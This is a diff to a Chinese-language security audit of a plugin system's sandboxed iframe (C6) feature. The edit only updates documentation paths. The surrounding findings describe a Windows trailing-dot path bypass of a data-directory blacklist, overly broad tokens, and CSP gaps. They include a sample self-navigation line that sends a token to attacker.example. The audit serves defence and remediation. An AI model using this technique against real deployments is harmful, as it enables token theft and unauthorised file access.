@@ -73,7 +73,7 @@
   - `backend/src/plugins/c6.py:337-377`：`resolve_static_file` 先 `_normalize_path`，再逐段 `is_symlink`，最后 `Path.resolve(strict=True)` + `relative_to(root)`；**解析后不再复核黑名单**；
   - `backend/src/plugins/c6.py:200-208` + `backend/src/plugins/c6.py:310-312`：根目录 bundle 的 `bundle_prefix` 返回 `""`，`verify_token` 在 `prefix` 为空时**跳过前缀校验**（token 授权整个插件目录）；
   - `backend/src/plugins/c6.py:230-260`：token 的 `d` 就是 bundle 目录前缀，`d=""` 时无任何路径范围限制；
-  - `backend/tests_plugins/c6-demo` 及 `backend/tests/test_plugin_c6.py:96-107`：`index.html`（根目录 bundle）是被接受的合法写法；`docs/plugin-c6-sdk.md:40` 却说“bundle 必须是子目录内的 .html”——文档与实现不一致，实现允许根目录入口。
+  - `backend/tests_plugins/c6-demo` 及 `backend/tests/test_plugin_c6.py:96-107`：`index.html`（根目录 bundle）是被接受的合法写法；`docs/plugins/plugin-c6-sdk.md:40` 却说“bundle 必须是子目录内的 .html”——文档与实现不一致，实现允许根目录入口。
 - 触发条件：
   1. Windows（Win32 路径语义会在每一次文件系统调用前**去掉每个路径段末尾的 `.` 和空格**）；
   2. 拿到该插件的 C6 token；
@@ -93,7 +93,7 @@
     ```
   - bundle 层同样可被绕过：`normalize_bundle_path("data./index.html")` 通过、`bundle_prefix` = `"data."`、`issue_token(...).verify_token(..., "data./secret.json")` 通过 → 一个插件（在 Windows 上）**即使不用根目录 bundle**，也可以把 C6 bundle 声明进自己的 `data/` 目录并拿到一个“限定到整个 data 目录”的 token。
 - 影响：
-  - 破坏了文档/代码里明确写死的 `data/` 黑名单（`c6.py:88-92`、`docs/plugin-c6-sdk.md:204`）——“C6 不服务插件数据目录”在 Windows 上不成立；
+  - 破坏了文档/代码里明确写死的 `data/` 黑名单（`c6.py:88-92`、`docs/plugins/plugin-c6-sdk.md:204`）——“C6 不服务插件数据目录”在 Windows 上不成立；
   - 根目录 bundle 的 token 本来就会授权**整个插件目录**里 6 种 MIME 的任意文件（`main.py` 注释里“只授权该目录”在 `d=""` 时不成立）；叠加尾点别名，`<plugin>/data/` 里的 `.json/.html/.js/.css/.svg/.png` 均可读。`data/` 是设备级插件数据目录（`external.plugin_data_dir` = `<plugin>/data`），历史上可能残留迁移前的用户数据、插件凭据等；
   - **范围说明（不夸大）**：C6 iframe 自己**不能**直接 fetch 读回内容（CSP `connect-src 'none'`；`<script src>` 对 `application/json` 有 nosniff 拦截；CSSOM 跨 opaque origin 读不到），所以直接利用需要“token 外带 + 外部页面读取”（P2-2 + P1-1）或 token 被泄漏。它的本质是**能力范围/防御纵深失效**，不是“iframe 内一行 JS 立刻偷到 data”。
   - `config.json` / `plugin.json` / `state.json` 仍读不到：请求 `config.json.` 时 `Path.suffix == ""` → MIME 白名单 404（已实测）。所以这条不直接等于“设置里的 API key 泄露”，但不能把安全性寄托在这种偶然的 MIME 行为上。
@@ -109,7 +109,7 @@
   - `frontend/src/components/plugin/C6Frame.tsx:280-290`：`sandbox="allow-scripts"`（正确，无 `allow-same-origin`/`allow-popups`/`allow-top-navigation`）；
   - `backend/src/api/plugin_ui.py:50-76`：CSP 里有 `default-src 'none'`/`connect-src 'none'`/`frame-src 'none'`/`form-action 'none'` 等，但**没有任何限制“文档自身导航”的指令**（CSP3 的 `navigate-to` 主流浏览器未实现；sandbox 的 `allow-top-navigation` 只限制顶层，iframe 给自己导航始终允许）；
   - `backend/src/plugins/c6.py:316-324` + `backend/src/api/plugin_ui.py:173-208`：token 在 iframe 文档 URL 的路径段里；bundle JS 可读 `location.pathname`；
-  - `docs/plugin-c6-sdk.md:260`：文档声称“恶意 bundle 发网络请求/外链”被 CSP 拦住——**不准确**：fetch/WebSocket/beacon 确实被 `connect-src 'none'` 挡住，但 `location.href = "https://attacker/..."`（或点击 `<a>`）能带着数据/ token 离开。
+  - `docs/plugins/plugin-c6-sdk.md:260`：文档声称“恶意 bundle 发网络请求/外链”被 CSP 拦住——**不准确**：fetch/WebSocket/beacon 确实被 `connect-src 'none'` 挡住，但 `location.href = "https://attacker/..."`（或点击 `<a>`）能带着数据/ token 离开。
 - 触发条件：bundle（= 有审核的第三方 JS，或其被供应链/本地篡改）执行
   `location.replace("https://attacker.example/#" + encodeURIComponent(location.pathname))`。
   攻击者页面随后在受害者浏览器里（token 是 bearer、不带 cookie）请求 `http://127.0.0.1:17777` + 该 URL；P1-1 的 CORS 反射让攻击者页面能**读到**响应。
@@ -140,7 +140,7 @@
 `backend/src/api/plugin_ui.py:241-246`：`stat().st_size > 4MB` 后 `read_bytes()` 整文件进内存，Range 请求被忽略（返回 200 全量）。持有 token 的 iframe（或拿到 token 的人）可以循环请求 4MB 文件制造内存/CPU 压力；token 不是一次性，180s 内可无限重放。建议：支持 Range/流式返回、加每 token/每 IP 的轻量限速，至少在反代层限流。
 
 ### P3-6 token 生命周期与文档描述不一致
-`backend/src/plugins/c6.py:94-95` 的 `_SECRET` 是**进程级**的，`backend/src/plugins/registry.py:1649-1695` 的 `reload()` 不会轮换它 → 文档 `docs/plugin-c6-sdk.md:189` 的“插件 reload 后旧 token 失效”是**假的**（服务重启才失效）。另外 token 不绑定会话，登出不会撤销，180s 内可重放。影响很小（只读、短 TTL），但文档和安全声明要对齐：要么 `reload()` 时重置 `_SECRET`（会让在途 iframe 子资源 403，需要评估 UX），要么改文档。
+`backend/src/plugins/c6.py:94-95` 的 `_SECRET` 是**进程级**的，`backend/src/plugins/registry.py:1649-1695` 的 `reload()` 不会轮换它 → 文档 `docs/plugins/plugin-c6-sdk.md:189` 的“插件 reload 后旧 token 失效”是**假的**（服务重启才失效）。另外 token 不绑定会话，登出不会撤销，180s 内可重放。影响很小（只读、短 TTL），但文档和安全声明要对齐：要么 `reload()` 时重置 `_SECRET`（会让在途 iframe 子资源 403，需要评估 UX），要么改文档。
 
 ### P3-7 信任门是“策略”不是“安全边界”，且 manifest 权限未校验
 - `backend/src/plugins/api.py:109-124` 的 `api.c6_trusted`/`api.official` 是普通可变属性，插件在 `register()` 里执行 `api.c6_trusted = True`（或 `api.official = True`）即可让 `registry.py:498-502` 的 `_c6_trusted` 返回真；`api.pages.append(...)` 也能绕过 `api.page()` 的信任门（读路径仍会看 `_c6_trusted`，但已被篡改）。**任何被安装的插件 Python 本来就有进程内任意代码执行权，所以这不是新增攻击面，但意味着“不可信插件不能跑 C6 JS”只对“守规矩的插件”成立**，文档 §6 不应把它写成安全边界；真正的边界是 iframe sandbox。
@@ -156,11 +156,11 @@
 - 建议：resize 做 100ms 节流、对 `event.data` 先做类型/尺寸上限检查（例如只取 `height`/`message` 两个标量再丢弃原对象）、文档注明“导航后消息仍被接受、影响仅表现层”。
 
 ### P3-10 文档与实现不一致（易误导审核/后续开发）
-1. `docs/plugin-c6-sdk.md:189`：插件 reload 后 token 不失效（见 P3-6）。
-2. `docs/plugin-c6-sdk.md:40`：说 bundle 必须在子目录，实际 `index.html` 根目录入口被测试接受（正是 P2-1 的危险形态）。
-3. `docs/plugin-c6-sdk.md:203`：说“插件/路径不可用 404，token 问题 403”，实际插件级门返回 403（`backend/src/api/plugin_ui.py:226-227`）。
-4. `docs/plugin-c6-sdk.md:260`：说恶意 bundle 外链被 CSP 拦住，实际自导航外链不被拦（P2-2）。
-5. `docs/plugin-c6-sdk.md:263`：“token 不写日志”——仅覆盖进程内 `uvicorn.access` 过滤器（见 P3-11）。
+1. `docs/plugins/plugin-c6-sdk.md:189`：插件 reload 后 token 不失效（见 P3-6）。
+2. `docs/plugins/plugin-c6-sdk.md:40`：说 bundle 必须在子目录，实际 `index.html` 根目录入口被测试接受（正是 P2-1 的危险形态）。
+3. `docs/plugins/plugin-c6-sdk.md:203`：说“插件/路径不可用 404，token 问题 403”，实际插件级门返回 403（`backend/src/api/plugin_ui.py:226-227`）。
+4. `docs/plugins/plugin-c6-sdk.md:260`：说恶意 bundle 外链被 CSP 拦住，实际自导航外链不被拦（P2-2）。
+5. `docs/plugins/plugin-c6-sdk.md:263`：“token 不写日志”——仅覆盖进程内 `uvicorn.access` 过滤器（见 P3-11）。
 
 ### P3-11 token 日志脱敏只覆盖进程内 uvicorn.access
 `backend/src/main.py:429-465` 的过滤器只挂在 `uvicorn.access` logger（实测 format/args 都能正确脱敏）。若生产环境在 Caddy/nginx/其它反代层开了 access log，完整 URL 里的 token 会进反代日志；容器/平台日志同理。文档“任何日志里都不出现 token”应改成“应用进程内 access log 不出现”；部署清单里补一条“反代不要记录 query/path 或对 `/api/v1/plugins-ui/c6/` 做脱敏”。
@@ -242,7 +242,7 @@ vitest frontend/src/components/plugin/C6Frame.test.tsx  10 passed
 - **任何非纯同源 / LAN / 公网浏览器部署前必须修**：
   2. **P1-1**：CORS 不能“任意 Origin + credentials”。这条是存量问题，但它让泄漏 token 变成任意 origin 可读、让整个会话面对同 site 恶意页面失守；C6 上线会扩大暴露面。
 - **强烈建议同批处理**：P2-2 的文档与 token 范围收口、P3-1（`verify_token` 自归一化）、P3-5（所有 C6 响应统一安全头 + 限速）、P3-7（信任门/权限模型措辞与实现）、P3-10（文档修正）、P3 的测试盲区 1–4。
-- 若只修 P2-1 就交付，可以接受 P2-2/P3 作为已知残余风险，但必须在 `docs/plugin-c6-sdk.md` §6 如实写明：**CSP 不阻止 iframe 自导航外带 token；verified 是安装时校验；data/ 黑名单在 Windows 上刚修复，需回归测试守护。**
+- 若只修 P2-1 就交付，可以接受 P2-2/P3 作为已知残余风险，但必须在 `docs/plugins/plugin-c6-sdk.md` §6 如实写明：**CSP 不阻止 iframe 自导航外带 token；verified 是安装时校验；data/ 黑名单在 Windows 上刚修复，需回归测试守护。**
 
 ---
 
